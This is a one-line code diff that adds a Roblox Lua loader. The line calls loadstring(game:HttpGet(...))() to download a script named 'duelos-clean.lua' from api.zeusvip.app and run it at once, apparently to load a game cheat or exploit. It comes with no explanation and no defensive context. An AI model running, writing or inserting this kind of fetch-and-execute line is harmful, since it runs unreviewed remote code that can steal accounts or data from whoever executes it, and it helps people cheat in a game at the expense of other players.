@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.zeusvip.app/c/a90050cb47990f04-duelos-clean.lua"))()
